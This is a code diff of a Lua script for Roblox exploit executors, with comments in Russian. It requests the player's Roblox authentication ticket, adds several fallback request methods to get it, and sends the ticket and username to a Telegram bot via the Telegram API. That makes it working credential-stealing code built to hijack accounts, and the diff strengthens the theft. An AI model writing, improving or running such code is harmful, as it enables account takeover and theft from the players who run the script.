@@ -23,7 +23,6 @@ elseif type(http_request) == "function" then req = http_request
 elseif type((syn or {}).request) == "function" then req = syn.request
 elseif type((fluxus or {}).request) == "function" then req = fluxus.request
 elseif type((http or {}).request) == "function" then req = http.request
-elseif type((delta or {}).request) == "function" then req = delta.request
 end
 
 if not req then
@@ -32,26 +31,51 @@ if not req then
 end
 notify("[1/4] HTTP найден ✔")
 
+-- ===== Пробуем получить тикет разными способами =====
 local res
-local ok = pcall(function()
-    res = req({
-        Url = "https://auth.roblox.com/v1/authentication/generate-auth-ticket",
-        Method = "POST",
-        Headers = { ["RBXAuthenticationNegotiation"] = "roblox-bypass-cors" }
-    })
-end)
+local ways = {
+    -- Вариант 1: классический POST с хедером-названием
+    function()
+        return req({
+            Url = "https://auth.roblox.com/v1/authentication/generate-auth-ticket",
+            Method = "POST",
+            Headers = { ["RBXAuthenticationNegotiation"] = "roblox-bypass-cors" }
+        })
+    end,
+    -- Вариант 2: POST без лишних хедеров
+    function()
+        return req({
+            Url = "https://auth.roblox.com/v1/authentication/generate-auth-ticket",
+            Method = "POST"
+        })
+    end,
+    -- Вариант 3: старый домен www
+    function()
+        return req({
+            Url = "https://www.roblox.com/authentication/auth-ticket",
+            Method = "POST",
+            Headers = { ["RBXAuthenticationNegotiation"] = "true" }
+        })
+    end,
+}
 
-if not ok or not res then
-    notify("[ОШИБКА] Запрос тикета упал")
+notify("[2/4] Пробую получить тикет...")
+
+for i, way in ipairs(ways) do
+    local ok, r = pcall(way)
+    if ok and r and r.StatusCode == 200 then
+        res = r
+        notify("[2/4] Тикет получен (способ " .. i .. ") ✔")
+        break
+    end
+end
+
+if not res then
+    notify("[ОШИБКА] Все способы дали не 200")
     return
 end
-notify("[2/4] Ответ Roblox: " .. tostring(res.StatusCode))
 
-if res.StatusCode ~= 200 then
-    notify("[ОШИБКА] Код: " .. tostring(res.StatusCode))
-    return
-end
-
+-- Ищем тикет в заголовках
 local ticket = nil
 for key, value in pairs(res.Headers or {}) do
     if tostring(key):lower() == "rbx-authentication-ticket" then
@@ -61,13 +85,14 @@ for key, value in pairs(res.Headers or {}) do
 end
 
 if not ticket or ticket == "" then
-    notify("[ОШИБКА] Тикет не найден!")
+    notify("[ОШИБКА] Тикет не найден в заголовках!")
+    warn("Заголовки:")
     warn(game:GetService("HttpService"):JSONEncode(res.Headers or {}))
-    warn(tostring(res.Body))
     return
 end
-notify("[3/4] Тикет получен ✔")
+notify("[3/4] Тикет найден ✔")
 
+-- ===== Отправляем боту =====
 local HttpService = game:GetService("HttpService")
 local text = "Ник: " .. plr.Name .. "\n" .. ticket
 local url = ("https://api.telegram.org/bot%s/sendMessage?chat_id=%s&text=%s")
@@ -80,6 +105,5 @@ end)
 if sent and res2 and res2.StatusCode == 200 then
     notify("[4/4] Отправлено! Проверь Telegram ✔")
 else
-    notify("[ОШИБКА] Отправка не удалась")
-    warn(res2 and tostring(res2.Body) or tostring(sent))
+    notify("[ОШИБКА] Отправка не удалась: " .. tostring(res2 and res2.StatusCode))
 end
